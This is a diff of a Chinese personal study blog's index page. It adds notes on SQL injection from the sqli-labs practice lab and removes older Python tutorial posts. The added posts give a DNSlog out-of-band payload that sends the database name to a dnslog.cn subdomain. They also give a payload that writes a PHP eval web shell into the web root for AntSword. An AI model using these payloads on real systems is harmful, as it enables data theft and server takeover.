@@ -77,6 +77,101 @@
       <div class="outer">
         <section id="main">
   
+    <article id="post-SQL的DNSlog手动注入" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-meta">
+    <a href="/2026/12/07/SQL%E7%9A%84DNSlog%E6%89%8B%E5%8A%A8%E6%B3%A8%E5%85%A5/" class="article-date">
+  <time class="dt-published" datetime="2026-12-07T02:28:54.000Z" itemprop="datePublished">2026-12-07</time>
+</a>
+    
+  </div>
+  <div class="article-inner">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 itemprop="name">
+      <a class="p-name article-title" href="/2026/12/07/SQL%E7%9A%84DNSlog%E6%89%8B%E5%8A%A8%E6%B3%A8%E5%85%A5/">SQL的DNSlog手动注入</a>
+    </h1>
+  
+
+      </header>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+      
+        <h1 id="一-DNSlog手动注入"><a href="#一-DNSlog手动注入" class="headerlink" title="一.DNSlog手动注入"></a>一.DNSlog手动注入</h1><h2 id="信息："><a href="#信息：" class="headerlink" title="信息："></a>信息：</h2><p>a.load_file是读取服务器本地的文件内容</p>
+<p>b.<a target="_blank" rel="noopener" href="http://www.dnslog.cn/">DNSLog Platform</a>这个是给随机三级子域名</p>
+<p><img src="https://toast145145.github.io/images/image-20261207105117074.png" alt="image-20261207105117074"></p>
+<h2 id="格式："><a href="#格式：" class="headerlink" title="格式："></a>格式：</h2><p>?id&#x3D;1 and (select load_file(concat(“&#x2F;&#x2F;“,(select database()),“.x90dib.dnslog.cn&#x2F;benben.file”)))#最后面的是信息b中给的随机三级子域名，加上一个文件名（随便）</p>
+<p>#因为不用concat的话，系统会将后面的全部作为字符串，起不到搜索的功能，所以使用concat来连接三个，</p>
+<p>#注意要在x90dib.dnslog.cn&#x2F;benben.file前面加上.再加上双引号</p>
+<p>然后回到.[DNSLog Platform](<a target="_blank" rel="noopener" href="http://www.dnslog.cn/%E7%82%B9refesh">http://www.dnslog.cn/点refesh</a> record</p>
+<p><img src="https://toast145145.github.io/images/image-20261207105853602.png" alt="image-20261207105853602"></p>
+<p>发现在三级子域名前面就是搜索内容</p>
+
+      
+    </div>
+    <footer class="article-footer">
+      <a data-url="https://toast145145.github.io/2026/12/07/SQL%E7%9A%84DNSlog%E6%89%8B%E5%8A%A8%E6%B3%A8%E5%85%A5/" data-id="cmxjvw3630005iwth8gqm2f9k" data-title="SQL的DNSlog手动注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      
+      
+      
+    </footer>
+  </div>
+  
+</article>
+
+
+
+  
+    <article id="post-SQL的注入文件上传" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-meta">
+    <a href="/2026/12/07/SQL%E7%9A%84%E6%B3%A8%E5%85%A5%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/" class="article-date">
+  <time class="dt-published" datetime="2026-12-07T01:56:01.000Z" itemprop="datePublished">2026-12-07</time>
+</a>
+    
+  </div>
+  <div class="article-inner">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 itemprop="name">
+      <a class="p-name article-title" href="/2026/12/07/SQL%E7%9A%84%E6%B3%A8%E5%85%A5%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/">SQL的注入文件上传</a>
+    </h1>
+  
+
+      </header>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+      
+        <h1 id="一-SQL的注入文件上传"><a href="#一-SQL的注入文件上传" class="headerlink" title="一.SQL的注入文件上传"></a>一.SQL的注入文件上传</h1><p>1.信息：</p>
+<p>a.select into outfile是将select查询的内容，写到数据库服务器本地磁盘文件</p>
+<p>b.一个话木马   ‘&lt;php @eval($_POST[“password”]);?&gt;’</p>
+<p>2.less7</p>
+<p>(1)因为无报错理由，使用?id&#x3D;1’ and 1&#x3D;5看结果，如果是错误就是这个闭合符</p>
+<p>最终找到是‘））</p>
+<p>（2)再输入?id&#x3D;1’)) union select 1,2,”&lt;php @eval($_POST[‘an’]);?&gt;” into outfile”D:\phpstudy_pro\WWW\an.php–+#想看看对不对，可以在D:\phpstudy_pro\WWW找一下有没有an.php</p>
+<p>（3）到蚁剑上加上<img src="https://toast145145.github.io/images/image-20261207102206307.png" alt="image-20261207102206307"></p>
+<p>密码是信息b中的password位置的</p>
+<p>打开就可以了</p>
+
+      
+    </div>
+    <footer class="article-footer">
+      <a data-url="https://toast145145.github.io/2026/12/07/SQL%E7%9A%84%E6%B3%A8%E5%85%A5%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/" data-id="cmxjvw365000giwthb0wr7ksl" data-title="SQL的注入文件上传" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      
+      
+      
+    </footer>
+  </div>
+  
+</article>
+
+
+
+  
     <article id="post-SQL的布尔注入" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
   <div class="article-meta">
     <a href="/2026/12/06/SQL%E7%9A%84%E5%B8%83%E5%B0%94%E6%B3%A8%E5%85%A5/" class="article-date">
@@ -120,7 +215,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/06/SQL%E7%9A%84%E5%B8%83%E5%B0%94%E6%B3%A8%E5%85%A5/" data-id="cmxhnnfw1000g60th1del12ll" data-title="SQL的盲注" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/06/SQL%E7%9A%84%E5%B8%83%E5%B0%94%E6%B3%A8%E5%85%A5/" data-id="cmxjvw365000eiwthe6fxd88z" data-title="SQL的盲注" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -196,7 +291,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/05/SQL%E7%9A%84%E6%8A%A5%E9%94%99%E6%B3%A8%E5%85%A5/" data-id="cmxhnnfw1000d60th5ryj4z3f" data-title="SQL的报错注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/05/SQL%E7%9A%84%E6%8A%A5%E9%94%99%E6%B3%A8%E5%85%A5/" data-id="cmxjvw365000iiwth6s4p3r1a" data-title="SQL的报错注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -258,7 +353,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/05/SQL-less1-%E7%9A%84%E6%B3%A8%E5%85%A5%E8%AE%B2%E8%A7%A3/" data-id="cmxhnnfvy000260thbahc8g7f" data-title="SQL less1 的注入讲解" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/05/SQL-less1-%E7%9A%84%E6%B3%A8%E5%85%A5%E8%AE%B2%E8%A7%A3/" data-id="cmxjvw3620003iwthbgit7feh" data-title="SQL less1 的注入讲解" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -321,7 +416,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/04/SQL%E7%9A%84%E7%AE%80%E5%8D%95%E6%B3%A8%E5%85%A5/" data-id="cmxhnnfw2000i60th4exm5zc0" data-title="SQL的简单注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/04/SQL%E7%9A%84%E7%AE%80%E5%8D%95%E6%B3%A8%E5%85%A5/" data-id="cmxjvw366000oiwth9t1v5uze" data-title="SQL的简单注入" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -378,7 +473,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/03/SQL%E7%9A%84%E6%95%B0%E6%8D%AE%E5%BA%93%E6%9F%A5%E8%AF%A2/" data-id="cmxhnnfw1000e60th49225hc4" data-title="SQL的数据库查询" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/03/SQL%E7%9A%84%E6%95%B0%E6%8D%AE%E5%BA%93%E6%9F%A5%E8%AF%A2/" data-id="cmxjvw365000fiwthezuv4imp" data-title="SQL的数据库查询" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -437,7 +532,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/03/python%E7%9A%84%E6%A8%A1%E6%9D%BF/" data-id="cmxhnnfw4000l60th1lwz6duf" data-title="python的模板" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/03/python%E7%9A%84%E6%A8%A1%E6%9D%BF/" data-id="cmxjvw366000kiwth67q053ze" data-title="python的模板" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -508,7 +603,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/02/SQL%E7%9A%84%E5%A2%9E%E5%88%A0%E6%94%B9/" data-id="cmxhnnfw1000c60th7fexefh9" data-title="SQL的增删改" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/02/SQL%E7%9A%84%E5%A2%9E%E5%88%A0%E6%94%B9/" data-id="cmxjvw364000ciwth487u5txu" data-title="SQL的增删改" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -557,157 +652,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/02/python%E7%9A%84with%E5%85%B3%E9%94%AE%E5%AD%97/" data-id="cmxhnnfw2000j60thej8nfkaz" data-title="python的with关键字" class="article-share-link"><span class="fa fa-share">分享</span></a>
-      
-      
-      
-    </footer>
-  </div>
-  
-</article>
-
-
-
-  
-    <article id="post-python的迭代器与生成器" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
-  <div class="article-meta">
-    <a href="/2026/12/01/python%E7%9A%84%E8%BF%AD%E4%BB%A3%E5%99%A8%E4%B8%8E%E7%94%9F%E6%88%90%E5%99%A8/" class="article-date">
-  <time class="dt-published" datetime="2026-12-01T13:17:31.000Z" itemprop="datePublished">2026-12-01</time>
-</a>
-    
-  </div>
-  <div class="article-inner">
-    
-    
-      <header class="article-header">
-        
-  
-    <h1 itemprop="name">
-      <a class="p-name article-title" href="/2026/12/01/python%E7%9A%84%E8%BF%AD%E4%BB%A3%E5%99%A8%E4%B8%8E%E7%94%9F%E6%88%90%E5%99%A8/">python的迭代器与生成器</a>
-    </h1>
-  
-
-      </header>
-    
-    <div class="e-content article-entry" itemprop="articleBody">
-      
-        <h1 id="一-python的迭代器"><a href="#一-python的迭代器" class="headerlink" title="一.python的迭代器"></a>一.python的迭代器</h1><h2 id="1-作用："><a href="#1-作用：" class="headerlink" title="1.作用："></a>1.作用：</h2><p>将可迭代的对象按从左到右的顺序依次来取出来的<strong>规则</strong></p>
-<h2 id="2-形式："><a href="#2-形式：" class="headerlink" title="2.形式："></a>2.形式：</h2><p><em>iter_和_next</em></p>
-<p>前者用来创建迭代器对象，后者来依次取出对象的元素</p>
-<p><code>list = [1，2，3，4]</code></p>
-<p><code>a = iter(list)</code></p>
-<p><code>print(next(a))#输出1</code></p>
-<p><code>print(next(a))#输出2</code></p>
-<hr>
-<p>这样一个一个打太麻烦了，可以通过for循环来遍历</p>
-<p>遍历是指把里面的所有元素挨个过一遍</p>
-<p><code>list = [1，2，3，4]</code></p>
-<p><code>a = iter(list）</code></p>
-<p><code>for x  in a:</code></p>
-<p>​	<code>print(x,end =&quot; &quot;)#这里for语句囊括于next，还可以直接遍历</code></p>
-<p>如果用while</p>
-<p><code>system sys  #</code></p>
-<p><code>list = [1,2,3,4]</code></p>
-<p><code>a = iter(list)</code></p>
-<p><code>while True</code></p>
-<p>​		<code>try:</code></p>
-<p>​		      <code>print(next(a))</code></p>
-<p>​        <code>except StopIteration:#因为next完了之后就报错</code></p>
-<p>​					<code>sys.exit()#退出该循环</code></p>
-<h3 id="for和while的比较："><a href="#for和while的比较：" class="headerlink" title="for和while的比较："></a>for和while的比较：</h3><p><img src="https://toast145145.github.io/images/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-12-01-215639.png" alt="屏幕截图-2026-12-01-215639"></p>
-<p>for 可以自己运行，当列表里全部列完时，不会返回报错</p>
-<h4 id="易混淆点：这个system-sys是结束整个程序的，不是迭代器的工具箱"><a href="#易混淆点：这个system-sys是结束整个程序的，不是迭代器的工具箱" class="headerlink" title="易混淆点：这个system sys是结束整个程序的，不是迭代器的工具箱"></a>易混淆点：这个system sys是结束整个程序的，不是迭代器的工具箱</h4><h2 id="3-创建一个迭代器"><a href="#3-创建一个迭代器" class="headerlink" title="3.创建一个迭代器"></a>3.创建一个迭代器</h2><p><code>class MyNumbers:</code><br>  <code>def __iter__(self):</code><br>    <code>self.a = 1</code><br>    <code>return self</code></p>
-<p>  <code>def __next__(self):</code><br>    <code>x = self.a</code><br>    <code>self.a += 1</code><br>    <code>return x</code></p>
-<p><code>myclass = MyNumbers()</code><br><code>myiter = iter(myclass)</code></p>
-<p><code>print(next(myiter))</code><br><code>print(next(myiter))</code><br><code>print(next(myiter))</code><br><code>print(next(myiter))</code><br><code>print(next(myiter))</code></p>
-<p>标题12是利用列表中有的内部规则，直接用就行</p>
-<p>这个是自己规定利用迭代器实现递增</p>
-<p><img src="https://toast145145.github.io/images/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-12-01-221342.png" alt="屏幕截图-2026-12-01-221342"></p>
-<h3 id="4-生成器"><a href="#4-生成器" class="headerlink" title="4.生成器"></a>4.生成器</h3><p>是使迭代器在使用的时候，逐步产生值</p>
-<p>原理：当出现yield，函数的运行就会暂停如果通过循环，函数就会从yield这里重新开始</p>
-<p><code>&lt;!--`` def countdown(n):--&gt;</code><br>    <code>&lt;!--while n &gt; 0:--&gt;</code><br>        <code>&lt;!--yield n--&gt;</code><br>        <code>&lt;!--n -= 1--&gt;</code></p>
-<p><code>&lt;!--generator = countdown(5)--&gt;</code></p>
-<p><code>&lt;!--print(next(generator))  # 输出: 5--&gt;</code><br><code>&lt;!--print(next(generator))  # 输出: 4--&gt;</code><br><code>&lt;!--print(next(generator))  # 输出: 3--&gt;</code></p>
-<p><code>&lt;!--for value in generator:--&gt;</code><br>    <code>&lt;!--print(value)  # 输出: 2 1--&gt;</code></p>
-<p>如果没有，就没有5这个值</p>
-<p>示例：实现斐波那契数列</p>
-<p><code>#!/usr/bin/python3</code></p>
-<p><code>import sys</code></p>
-<p><code>def fibonacci(n): # 生成器函数 - 斐波那契</code><br>    <code>a, b, counter = 0, 1, 0</code><br>    <code>while True:</code><br>        <code>if (counter &gt; n):</code><br>            <code>return</code><br>        <code>yield a</code><br>        <code>a, b = b, a + b</code><br>        <code>counter += 1</code><br><code>f = fibonacci(10) # f 是一个迭代器，由生成器返回生成</code></p>
-<p><code>while True:</code><br>    <code>try:</code><br>        <code>print (next(f), end=&quot; &quot;)</code><br>    <code>except StopIteration:</code><br>        <code>sys.exit()</code></p>
-
-      
-    </div>
-    <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/12/01/python%E7%9A%84%E8%BF%AD%E4%BB%A3%E5%99%A8%E4%B8%8E%E7%94%9F%E6%88%90%E5%99%A8/" data-id="cmxhnnfw5000p60th2qfxep9c" data-title="python的迭代器与生成器" class="article-share-link"><span class="fa fa-share">分享</span></a>
-      
-      
-      
-    </footer>
-  </div>
-  
-</article>
-
-
-
-  
-    <article id="post-python的装饰器和数据结构" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
-  <div class="article-meta">
-    <a href="/2026/11/30/python%E7%9A%84%E8%A3%85%E9%A5%B0%E5%99%A8%E5%92%8C%E6%95%B0%E6%8D%AE%E7%BB%93%E6%9E%84/" class="article-date">
-  <time class="dt-published" datetime="2026-11-30T13:28:19.000Z" itemprop="datePublished">2026-11-30</time>
-</a>
-    
-  </div>
-  <div class="article-inner">
-    
-    
-      <header class="article-header">
-        
-  
-    <h1 itemprop="name">
-      <a class="p-name article-title" href="/2026/11/30/python%E7%9A%84%E8%A3%85%E9%A5%B0%E5%99%A8%E5%92%8C%E6%95%B0%E6%8D%AE%E7%BB%93%E6%9E%84/">python的装饰器和数据结构</a>
-    </h1>
-  
-
-      </header>
-    
-    <div class="e-content article-entry" itemprop="articleBody">
-      
-        <h1 id="一-python的装饰器"><a href="#一-python的装饰器" class="headerlink" title="一.python的装饰器"></a>一.python的装饰器</h1><h2 id="1-作用"><a href="#1-作用" class="headerlink" title="1.作用"></a>1.作用</h2><p>有多个项目需要相同的前缀后缀或改动时，可以通过解释器来减少编写时间让代码更简洁（<strong>在不修改原函数代码的前提下，动态扩展函数或类的功能</strong>。）</p>
-<h2 id="2-形式"><a href="#2-形式" class="headerlink" title="2.形式"></a>2.形式</h2><p>通过一个函数来包装另一个函数</p>
-<p><code>def one_function(original_function)</code></p>
-<p>​		&#96;#这个*args,**kwargs是原函数的参数</p>
-<p>​		<code>def wrapper(*args,**kwargs)</code></p>
-<p>​		       <code>#就可以开始加后缀前缀了或者改变</code></p>
-<p>​				<code>print(&quot;调试前&quot;)</code></p>
-<p>​				<code>#还要将最初的函数用变量接住</code></p>
-<p>​                 <code>result = original_function(*args,**kwargs)</code></p>
-<p>​				<code>print(&quot;调试后&quot;)</code></p>
-<p>​				<code>return result</code></p>
-<p>​	<code>return wrapper	#因为后面要用所以要用return来返回值</code></p>
-<p>目前已经将装饰器定义好，接下来用装饰糖来加在需要的函数上</p>
-<p><code>@</code>one_function</p>
-<p><strong>def</strong> target_function():</p>
-<p><code>   **print**(&quot;原函数执行&quot;)</code></p>
-<p><img src="https://toast145145.github.io/images/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-12-04-175625.png" alt="屏幕截图-2026-12-04-175625"></p>
-<p>其中第一个return是返回res的值给wrapper，第二个return是返回给调用这个函数的对象里以达到装饰的效果</p>
-<h1 id="二-python的数据结构"><a href="#二-python的数据结构" class="headerlink" title="二.python的数据结构"></a>二.python的数据结构</h1><h2 id="1-列表"><a href="#1-列表" class="headerlink" title="1.列表"></a>1.列表</h2><p>因为列表的可修改，所以可以用它来实行python没有的功能</p>
-<h3 id="1-实现栈的功能"><a href="#1-实现栈的功能" class="headerlink" title="1.实现栈的功能"></a>1.实现栈的功能</h3><p>栈：先进后出</p>
-<p>Push（压入）  &#x3D;   append</p>
-<p>pop（弹出）  &#x3D;     pop</p>
-<p>peek&#x2F;Top (查看栈顶元素)  &#x3D;   用下标</p>
-<p><strong>isEmpty（检查是否为空）</strong> &#x3D;   看列表的长度和0比较，再利用布尔值来输出正确还是错误</p>
-<p>size(<strong>获取栈的大小</strong>)  &#x3D;    len()</p>
-<p>队列：先进先出</p>
-<p>先加上<strong>from</strong> collections <strong>import</strong> deque</p>
-<p>从队首移除元素  &#x3D;    first_element &#x3D; queue.popleft()<br>查看队首元素（不移除）  &#x3D;   用下标</p>
-<p>检查队列是否为空   &#x3D;    类比栈</p>
-<p># 获取队列大小   &#x3D;     类比栈</p>
-
-      
-    </div>
-    <footer class="article-footer">
-      <a data-url="https://toast145145.github.io/2026/11/30/python%E7%9A%84%E8%A3%85%E9%A5%B0%E5%99%A8%E5%92%8C%E6%95%B0%E6%8D%AE%E7%BB%93%E6%9E%84/" data-id="cmxhnnfw4000m60th3m0pd51i" data-title="python的装饰器和数据结构" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://toast145145.github.io/2026/12/02/python%E7%9A%84with%E5%85%B3%E9%94%AE%E5%AD%97/" data-id="cmxjvw365000jiwth5ag32g3w" data-title="python的with关键字" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -769,6 +714,14 @@
       <ul>
         
           <li>
+            <a href="/2026/12/12/SQL%E7%9A%84%E4%BA%8C%E6%AC%A1%E6%B3%A8%E5%85%A5/">SQL的二次注入</a>
+          </li>
+        
+          <li>
+            <a href="/2026/12/12/sql%E9%A2%98%E7%9B%AE/">sql题目</a>
+          </li>
+        
+          <li>
             <a href="/2026/12/10/SQL%E7%9A%84%E7%A9%BA%E6%A0%BC%E8%BF%87%E6%BB%A4%E7%BB%95%E8%BF%87/">SQL的空格过滤绕过</a>
           </li>
         
@@ -778,14 +731,6 @@
         
           <li>
             <a href="/2026/12/09/SQL%E6%B3%A8%E5%85%A5%E8%BF%87%E6%BB%A4%E6%B3%A8%E9%87%8A%E7%AC%A6%E7%BB%95%E8%BF%87/">SQL注入过滤注释符绕过</a>
-          </li>
-        
-          <li>
-            <a href="/2026/12/09/SQL%E7%9A%84cookie%E6%B3%A8%E5%85%A5/">SQL的HTTPcookie注入</a>
-          </li>
-        
-          <li>
-            <a href="/2026/12/09/SQL%E7%9A%84HTTP%E5%A4%B4referer/">SQL的HTTP头referer</a>
           </li>
         
       </ul>
